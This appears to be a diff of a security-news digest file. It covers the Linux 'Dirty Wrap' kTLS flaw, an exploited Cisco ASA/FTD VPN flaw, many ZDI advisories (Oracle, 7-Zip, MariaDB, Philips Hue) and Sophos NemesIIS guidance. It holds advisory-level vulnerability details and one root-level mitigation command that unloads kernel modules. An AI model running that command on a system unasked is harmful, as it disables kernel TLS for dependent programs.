-The fix commit for Dirty Wrap names both the original 2018 code and that earlier, incomplete fix. Public kernel patches for the bug were posted starting on October 30, so it had not stayed hidden for eight years.
-
-Niccolini wrote the fix. Two others, Kyle Zeng and Eddy Tsalolikhin, are credited with independently reporting the bug, and he has said he found it during an audit helped by a large language model.
-
-Dirty Wrap is the latest of several page-cache-write flaws found in the Linux kernel this year, after Copy Fail and the Dirty Frag chain. Because this one sits in the kernel's TLS code, the mitigations for those earlier flaws do not stop it, and its own mitigation does not stop them.
-
-Patching and Mitigation
-
-The fix is in the mainline kernel and in stable releases that shipped earlier this week. The CVE record lists the affected range as every kernel from 4.20 up to the fixed versions below, though whether a given machine is exposed also depends on its build and on backported code.
-
-Branch
-
-First fixed version
-
-Released
-
-6.1.y
-
-6.1.195
-
-Dec 14, 2026
-
-6.6.y
-
-6.6.165
-
-Dec 14, 2026
-
-6.12.y
-
-6.12.122
-
-Dec 14, 2026
-
-6.18.y
-
-6.18.68
-
-Dec 14, 2026
-
-7.3.y
-
-7.3.9
-
-Dec 14, 2026
-
-7.4 (mainline)
-
-7.4-rc6
-
-Dec 6, 2026
-
-The 7.4-rc6 fix is in a development release. Production systems should move to a fixed stable kernel from their distributor.
-
-Distributions ship the fix in their own kernel packages, and availability varies. The Debian tracker shows the fix in the unstable branch and in a trixie security update, while its bookworm packages are still marked vulnerable as of publication.
-
-Red Hat rates the flaw Important and gave it a preliminary severity score of 7.8. It had not listed fixed packages when this article was published, and Ubuntu had not yet published a page for the CVE.
-
-Until a fixed kernel is in place, the researcher's advice is to stop the kTLS module from loading, with a configuration entry and by then unloading it:
-
-echo "install tls /bin/false" | sudo tee /etc/modprobe.d/dirtywrap.confsudo modprobe -r bonding tls
-
-Blocking the module with a blacklist is not enough, because the bonding module pulls it in, and limiting unprivileged user namespaces does not help on hosts that load kTLS on their own, as some Ubuntu and SLES systems on AWS do. The same block also turns off kernel TLS for programs that rely on it, so patching is the better fix where it is available.
-
-### [Cisco Discloses Actively Exploited CVSS 10.0 VPN RCE Flaw in ASA and FTD Firewalls](https://thehackernews.com/2026/12/cisco-discloses-actively-exploited-cvss.html)
-2026-12-17 · The Hacker News
-Evidence: press · 6 sources · full text
-
-> A critical flaw in Cisco Secure Firewall ASA and FTD software has been exploited in the wild, Cisco warned yesterday
-
-A critical flaw in Cisco Secure Firewall ASA and FTD software has been exploited in the wild, Cisco warned yesterday.
-
-Tracked as CVE-2026-131524 (CVSS score: 10.0), the bug could allow a remote attacker with no login access to run code as root or crash the device. It sits in the VPN web server, which runs when remote-access VPN is turned on.
-
-The company said it learned of the attacks in November. The fix has existed since September 16: it shipped in a scheduled hardening release, where bug fixes share grouped CVEs instead of getting their own. The flaw received its own CVE and a public advisory, only yesterday.
-
-Those September releases do not cover four more VPN flaws disclosed alongside them yesterday, one of which could allow an attacker to connect to a VPN without authentication. A firewall patched in September can therefore still need the newer updates.
-
-A device is vulnerable if it runs an affected release and has SSL VPN enabled, or IKEv2 remote-access VPN with client services enabled. The CVE record lists 133 affected ASA releases and 60 FTD releases, the oldest being ASA 9.16.1 and FTD 7.0.0.
-
-Secure FMC Software, the management product, is not affected by any of the five flaws disclosed yesterday.
-
-In November, the company's Product Security Incident Response Team "became aware of active exploitation of this vulnerability," the advisory says. It does not say who is attacking, how many organizations were hit, when the attacks began, or what the attacks achieved.
-
-The flaw is at least the third VPN flaw in ASA and FTD software reported as exploited this year, after the August and October flaws, both of which could only be used to crash or reload devices.
-
-CISA added it to the Known Exploited Vulnerabilities catalog yesterday, giving U.S. federal civilian agencies until Saturday to apply the fixes, and flagged it for forensic triage.
-
-The fix shipped in September's hardening releases, the security advisory says. A device that installed the releases listed in the September hardening advisory is already protected against this flaw.
-
-The flaw came to light during work on a customer support case, and it had no CVE of its own until yesterday: under the company's disclosure model, bugs fixed in hardening releases share grouped CVEs rather than getting individual ones.
-
-Updating removes the flaw, not an intruder who already used it, so a firewall that sat exposed and unpatched needs a review as well as an update.
-
-The four other flaws, described in a separate SSL VPN advisory, affect the remote-access SSL VPN login of ASA and FTD software. They apply only where SSL VPN is enabled and the tunnel group authenticates users interactively, such as by LDAP, RADIUS, or a local user database.
-
-Deployments where every tunnel group, including the default one, uses certificate authentication with SCEP enrollment disabled are not affected. That exception applies to the four flaws only, not to the exploited one.
-
-The most serious CVE-2026-131525, rated 7.4, is an authentication bypass: a rejected login can leave a leftover authentication handle, and an attacker who reuses it could connect without authentication.
-
-The others could let an attacker hijack another user's in-progress login and connect without a password (CVE-2026-131527, rated 6.8), block another user's password or multi-factor challenge from completing (CVE-2026-131526, 5.3), or take over another user's pending VPN session (CVE-2026-131529, 5.3).
-
-The flaws work independently of one another, and a release affected by one may not be affected by the others. The company said it is "not aware of any public announcements or malicious use of the vulnerabilities," and it credits Ilyass El Hadi of Armadin and Himanshu Anand of watchTowr with reporting them.
-
-Cisco Secure Access, the company's cloud service, was also affected but has been fixed in the cloud, with no user action needed. The cloud-delivered firewall and cloud management products are not affected.
-
-What to Install
-
-The advisories point to one set of releases for the most complete coverage of all five flaws. Release trains marked migrate have no fixed build listed, and devices on them must move to a release that does.
-
-Cisco Secure Firewall ASA Software
-
-ASA release
-
-First fixed release
-
-9.18 and earlier
-
-Migrate to a fixed release
-
-9.20
-
-9.20.4.54
-
-9.22
-
-9.22.3.50
-
-9.23
-
-Migrate to a fixed release
-
-9.24
-
-9.24.10.3
-
-Cisco Secure FTD Software
-
-FTD release
-
-First fixed release
-
-7.2 and earlier
-
-Migrate to a fixed release
-
-7.4
-
-Hot fix 7.4.12-HZ-3 (7.4.13 planned, January 2027)
-
-7.6
-
-Hot fix 7.6.10-ES-1 (7.6.11 planned, January 2027)
-
-7.7
-
-Migrate to a fixed release
-
-10.0
-
-Migrate to a fixed release
-
-10.1
-
-Hot fix 10.1.1-F-2 (Secure Firewall 200 Series), 10.1.1-E-1 (other platforms)
-
-The January 2027 releases are planned, not out yet. The hot fixes can be installed now, but there is no workaround for any of the five flaws, so a device that cannot be updated remains exposed.
-
-The Cisco Software Checker maps a specific build to the advisories that affect it and the earliest releases that fix them.
-
-Why the Warning Came in December
-
-Cisco moved to this disclosure model in June: hardening releases on the first and third Wednesday of each month, with the bugs they fix grouped by weakness class and CVEs.
-
-The announcement says the emergency process for actively exploited flaws is unchanged, and that a flaw known to be exploited still gets an individual CVE.
-
-The same thing happened in October, when an exploited email gateway flaw had been fixed weeks earlier in a September hardening release.
-
-The advisories do not say when the flaw was found, whether one of September's grouped CVEs covered it, whether customers were privately warned beforehand, or what set the December disclosure date.
 
 ### [Critical Fortinet authentication bypass flaw under attack](https://www.theregister.com/security/2026/12/16/critical-fortinet-authentication-bypass-flaw-under-attack/5317115)
 2026-12-16 · The Register Security · Fortinet
@@ -19603,6 +19981,34 @@ In this environment, they said that defenders should treat a patch commit, a dow
 
 “For simple bug classes, you should assume a working exploit exists from that point in time. Teams should consider how their security operations can be updated to embed AI to help combat the speed and velocity of threats,” they added.
 
+### [ZDI-26-1268: Oracle Database XML DB Authorization Parsing Integer Underflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1268/)
+2026-12-15 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Oracle Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the parsing of XML DB Authorization headers. The issue results from the lack of proper validation of user-supplied data, which can result in an integer underflow before writing to memory. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspudec2026.html
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-15 - Coordinated public release of advisory
+
+2026-12-15 - Advisory Updated
+
+Credit
+
+Taisic Yun (@taisic_) of Theori, with Xint
+
 ### [Outrunning AI-Enabled Attacks: Closing the Speed Gap in Patching and Incident Response](https://www.sophos.com/en-us/blog/outrunning-ai-enabled-attacks-closing-the-speed-gap-in-patching-and-incident-response)
 2026-12-15 · Sophos Blogs · Sophos
 Evidence: first-party · single source · full text
@@ -22857,6 +23263,28 @@ The current post-quantum conversation gives security leaders a clear reason to b
 
 For a security director being asked where the organization stands today, useful answers can already come from the scans teams are running: which services still rely on quantum-vulnerable key exchange or public-key cryptography, where post-quantum capability exists, which systems should be assessed first, and whether that picture is improving as migration work progresses.
 
+### [ZDI-26-1267: 7-Zip CAB LZX Decoder Uninitialized Memory Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1267/)
+2026-12-11 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of 7-Zip
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of 7-Zip. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of CAB files. The issue results from the lack of proper initialization of memory prior to accessing it. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Fixed in 7-Zip 26.06https://github.com/ip7z/7zip/commit/d3296e39e1f1f92c7b41c0c3848e65640428d42d
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-11 - Coordinated public release of advisory
+
 ### [NemesIIS and IIS2Bleed: Windows Servers Need Separate .NET Framework and Windows Security Updates](https://news.google.com/rss/articles/CBMizgFBVV95cUxPZE5FQkpzM01FYzZoZm9PaExIVEt4bTZDVlZCSDFPSGRDLUVaM3NMVjUwbmZXbktFRlgtX1ZUcXBLdkFyelpmV1hqdWVPNmJHS0toa1lTcHc5ZHgzR2lWTkdTU1EyNkctd3A4VHZHbVdSbzk2MkFiTnlfS2dhaHRUcG1WSEZQeV80SThtY0RNdF9iaGhscThQV0ZDT2FPZUxOeXZZQ0QzbHNYMjZvMTlJeXF5SFpZSVU5V3NWdTByRkEyeGRXcUh0NlB1ZWVudw?oc=5)
 2026-12-11 · Google News: Kudelski Security · Kudelski Security
 Evidence: aggregator · 35 sources · no text
@@ -23050,46 +23478,6 @@ Tenable: CVE-2026-142748 (NemesIIS) FAQ
 Join Tenable's Research Special Operations (RSO) Team on Tenable Connect for further discussions on the latest cyber threats.
 
 Learn more about Tenable One, the Exposure Management Platform for the modern attack surface.
-
-### [NemesIIS (CVE-2026-142748) – Sophos Endpoint Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-endpoint-guidance)
-2026-12-11 · Sophos Blogs · Sophos
-Evidence: first-party · 35 sources · full text
-
-> Turn it on globally first: if the global setting is off, per-server settings have no effect
-
-Turn on tamper protection on every server. Payloads include EDR killers, and tamper protection stops them from switching Sophos off. Turn it on globally first: if the global setting is off, per-server settings have no effect. See Tamper Protection.
-
-Keep servers current. Confirm each IIS server has Sophos server protection installed, is checking in to Sophos Fusion and is fully up to date, so the latest protection capabilities reach it. Reboot to finish updates, and keep Windows patched.
-
-Deploy agents to every unprotected device. Help customers find servers and computers that have no Sophos agent by comparing the Sophos Fusion device list with Active Directory and their asset inventory, then install one on each. Start with internet-facing servers. Use the Server installer for servers and the Endpoint installer for Windows and macOS computers. Devices must be able to reach Sophos Fusion, so customers may need to adjust routing or firewall rules. See Install software.
-
-Check your threat policy. Verify that any disabled setting has a valid reason, and enable it if not. Your account health check shows what is disabled and is recommended to be enabled: https://fusion.sophos.com/manage/account-health-check-report
-
-Additionally, make sure IPS is on for Servers and Endpoints where possible:
-
-Threat Protection Policy:
-
-Protect Network Traffic ->
-
-Prevent malicious network traffic with packet inspection (IPS).
-
-Where possible, switch on the XDR trial. It lets you hunt with the Threat Hunt Assistant (see below). If you have issues, contact support.
-
-### [NemesIIS (CVE-2026-142748) – Sophos MDR Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-mdr-guidance)
-2026-12-11 · Sophos Blogs · Sophos
-Evidence: first-party · 35 sources · full text
-
-> We are prioritizing active and post-exploitation compromise first, so reconnaissance-only findings may take longer
-
-Please refer to the guidance below for Sophos MDR. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
-
-We're on it, 24x7. MDR is actively monitoring, detecting, hunting and responding now, so there is no need to raise a threat hunt request for peace of mind.
-
-Help us act faster. Set your response mode to Authorize and deploy agents everywhere you can, so we can see more and contain threats sooner.
-
-Act on every recommendation we send.
-
-If you think you have an active incident, call us. We are prioritizing active and post-exploitation compromise first, so reconnaissance-only findings may take longer. MDR Plus includes critical incident response, so use it.
 
 ### [NemesIIS (CVE-2026-142748): Remote code execution in IIS](https://securitylabs.datadoghq.com/articles/nemesiis-exploitation-and-detection/)
 2026-12-11 · Datadog Security Labs
@@ -25207,6 +25595,546 @@ Figure 2. Cato IPS blocks matching requests at the PoP when policy is set to Blo
 
 The post Cato CTRL Insights: NemesIIS exploitation attempts in the wild target IIS web servers appeared first on Cato Networks.
 
+### [ZDI-26-1266: MariaDB CONNECT Storage Engine Stack-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1266/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of MariaDB
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of MariaDB. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the processing of SQL queries. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a fixed-length stack-based buffer. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+MariaDB has issued an update to correct this vulnerability. More details can be found at: https://github.com/MariaDB/server/commit/0c8cfc362063b8cff16001e6e77b5ed06c16f4dd
+
+Disclosure Timeline
+
+2026-07-16 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1265: (Pwn2Own) Philips Hue Bridge Pro Race Condition Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1265/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Philips Hue Bridge Pro. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the AMLTEE kernel module. The issue results from the lack of proper locking when performing operations on an object. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root on the device.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Hank Chen (@Hank0438) of InnoEdge Labs
+
+### [ZDI-26-1264: (Pwn2Own) Philips Hue Bridge Pro Improper Handling of Exceptional Conditions Denial-of-Service Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1264/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to create a denial-of-service condition on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to create a denial-of-service condition on affected installations of Philips Hue Bridge Pro. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the handling of firmware uploads. The issue results from the lack of proper handling of error conditions. An attacker can leverage this in conjunction with other vulnerabilities to create a denial-of-service condition on the system.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+ByungYoung Yi (@yibarrack), and KeunHo Kim (@gn0sis__) of Out of Bounds (@oobs_io)
+
+### [ZDI-26-1263: (Pwn2Own) Philips Hue Bridge Pro Zigbee Firmware Fetcher Link Following Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1263/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code within a container on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Philips Hue Bridge Pro. An attacker must first obtain the ability to execute low-privileged code within a container on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the Zigbee Firmware Fetcher. By creating a symbolic link, an attacker can abuse the service to overwrite arbitrary files. An attacker can leverage this in conjunction with other vulnerabilities to escalate privileges and execute arbitrary code in the context of root on the device.
+
+Additional Details
+
+Fixed in version 6.7.2071656000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1262: (Pwn2Own) Philips Hue Bridge Pro Zigbee Firmware Fetcher External Control of File Path Arbitrary File Deletion Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1262/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code within a container on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to delete arbitrary files on affected installations of Philips Hue Bridge Pro. An attacker must first obtain the ability to execute low-privileged code within a container on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the Zigbee Firmware Fetcher. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1261: (Pwn2Own) Philips Hue Bridge Pro 050_load_container_image Unchecked Return Value Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1261/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Philips Hue Bridge Pro. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the 050_load_container_image boot script. The issue results from the lack of proper handling of error conditions. An attacker can leverage this in conjunction with other vulnerabilities to execute code in the context of root within the application container.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1260: (Pwn2Own) Philips Hue Bridge Pro Firmware Upload Incorrect Behaviour Order Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1260/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Signify Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Signify Philips Hue Bridge Pro. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the handling of firmware uploads. The issue results from incorrect implementation of a protection mechanism. An attacker can leverage this in conjunction with other vulnerabilities to execute code in the context of root within the application container.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1259: (Pwn2Own) Philips Hue Bridge Pro Firmware Upload Race Condition Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1259/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of firmware uploads. The issue results from the lack of proper locking when performing operations on an object. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1258: (Pwn2Own) Philips Hue Bridge Pro updated Race Condition Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1258/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of firmware uploads. The issue results from the lack of proper locking when performing operations on an object. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Joohyun Park (@cdor1) of Xint (@xint_official)
+
+### [ZDI-26-1257: (Pwn2Own) Philips Hue Bridge Pro Firmware Upload Reliance on Untrusted Inputs Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1257/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge Pro. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of firmware uploads. The issue results from using an attacker controlled value for a security decision. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-11-06 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Vũ Chí Thành (@vcth4nh) and Huỳnh Đức Tin (@ductinm) of VinSOC
+
+### [ZDI-26-1256: Philips Hue Bridge Pro Stack-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1256/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of Philips Hue Bridge Pro. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the HTTP service, which listens on TCP port 443 by default. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a fixed-length stack-based buffer. An attacker can leverage this vulnerability to execute code in the context of root.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-08-12 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Connor Ford @ByteInsight of TrendAI Zero Day Initiative
+
+### [ZDI-26-1255: Philips Hue Bridge Pro NULL Pointer Dereference Denial-of-Service Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1255/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to create a denial-of-service condition on affected installations of Philips Hue Bridge Pro
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to create a denial-of-service condition on affected installations of Philips Hue Bridge Pro. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the HTTP service, which listens on TCP port 443 by default. The issue results from dereferencing a null pointer. An attacker can leverage this vulnerability to create a denial-of-service condition on the system.
+
+Additional Details
+
+Fixed in version 6.6.2071632000https://www.philips-hue.com/en-us/support/release-notes/bridge-pro
+
+Disclosure Timeline
+
+2026-08-25 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Connor Ford @ByteInsight of TrendAI Zero Day Initiative
+
+### [ZDI-26-1254: (Pwn2Own) Philips Hue Bridge HomeKit Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1254/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Philips Hue Bridge. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the HomeKit Authentication service, which listens on TCP port 8080 by default. When handling pairing requests, the service does not properly enforce the expected order of authentication messages. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Fixed in version 6.6.1978753000https://www.philips-hue.com/en-us/support/release-notes/bridge
+
+Disclosure Timeline
+
+2026-07-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1253: (Pwn2Own) Philips Hue Bridge HomeKit Accessory Protocol Out-of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1253/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Philips Hue Bridge
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Philips Hue Bridge. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the HomeKit Accessory Protocol service, which listens on TCP port 8080 by default. When parsing HTTP requests, the process does not properly validate user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the device.
+
+Additional Details
+
+Fixed in version 6.6.1978753000https://www.philips-hue.com/en-us/support/release-notes/bridge
+
+Disclosure Timeline
+
+2026-07-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Sang Nguyen Thien (@gnas0x0018) and mistsu of Team ANHTUD
+
+### [ZDI-26-1252: (Pwn2Own) Philips Hue Bridge HomeKit Accessory Protocol http_parser_update Integer Overflow Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1252/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Philips Hue Bridge
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to disclose sensitive information on affected installations of Philips Hue Bridge. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the HomeKit Accessory Protocol service, which listens on TCP port 8080 by default. When parsing HTTP requests, the process does not properly validate user-supplied data, which can result in an integer overflow before allocating a buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the device.
+
+Additional Details
+
+Fixed in version 6.6.1978753000https://www.philips-hue.com/en-us/support/release-notes/bridge
+
+Disclosure Timeline
+
+2026-07-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+2026-12-10 - Advisory Updated
+
+Credit
+
+Sang Nguyen Thien (@gnas0x0018) and mistsu of Team ANHTUD
+
+### [ZDI-26-1251: e2fsprogs tune2fs EXT4 File System Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1251/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of e2fsprogs
+
+Vulnerability Details
+
